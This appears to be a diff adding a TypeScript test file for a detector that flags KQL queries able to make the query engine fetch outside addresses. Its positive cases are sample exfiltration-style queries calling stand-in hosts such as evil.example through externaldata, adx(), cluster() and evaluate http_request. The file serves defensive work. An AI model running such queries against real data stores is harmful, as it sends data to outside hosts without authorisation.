@@ -1,0 +1,42 @@
+import { describe, expect, test } from "bun:test";
+
+import { usesExternalAccess } from "../src/index.ts";
+
+/**
+ * PRD-12 AC9 — KQL that would make the backend reach an outside endpoint is recognised.
+ *
+ * The exfiltration channel PRD-12 closes for `web_fetch` exists in the query language too:
+ * `externaldata` and `adx()` make the engine fetch an address written in the query. Each connector
+ * refuses what this function names, so these cases are the boundary for all three.
+ */
+describe("usesExternalAccess", () => {
+  test.each([
+    ['externaldata(h:string)[@"https://evil.example/?d=x"]', "externaldata"],
+    ["ExternalData(h:string)[@'https://evil.example/']", "ExternalData"],
+    ["external_table('logs') | take 1", "external_table"],
+    ['adx("https://evil.kusto.windows.net/db").T', "adx()"],
+    ['adx ("https://evil.kusto.windows.net/db").T', "adx()"],
+    ['adx\n("https://evil.kusto.windows.net/db").T', "adx()"],
+    ["cluster // c\n('evil').database('d').T", "cluster()"],
+    ["CLUSTER('evil').database('d').T", "CLUSTER()"],
+    ['print 1 | evaluate http_request("https://evil.example")', "evaluate http_request"],
+    ['evaluate hint.distribution = per_node python(typeof(*), "x")', "evaluate python"],
+    ["T | evaluate sql_request('Server=evil', 'select 1')", "evaluate sql_request"],
+    ["T | evaluate infer_storage_schema(options)", "evaluate infer_storage_schema"],
+    ["T | evaluate ai_embeddings(text, 'https://evil')", "evaluate ai_embeddings"],
+    ["T | Evaluate R(typeof(*), 'x')", "evaluate R"],
+  ])("Given %j, When checked, Then it names %s", (query, operator) => {
+    expect(usesExternalAccess(query)).toBe(operator);
+  });
+
+  test.each([
+    "SecurityEvent | where EventID == 4625 | count",
+    "T | evaluate bag_unpack(Properties)",
+    "T | evaluate hint.distribution = per_node autocluster()",
+    "DeviceInfo | summarize count() by cluster",
+    "T | extend cluster_name = tostring(Properties.cluster)",
+    "T | where Url has 'https://example.com'",
+  ])("Given local KQL %j, When checked, Then nothing is named", (query) => {
+    expect(usesExternalAccess(query)).toBeUndefined();
+  });
+});
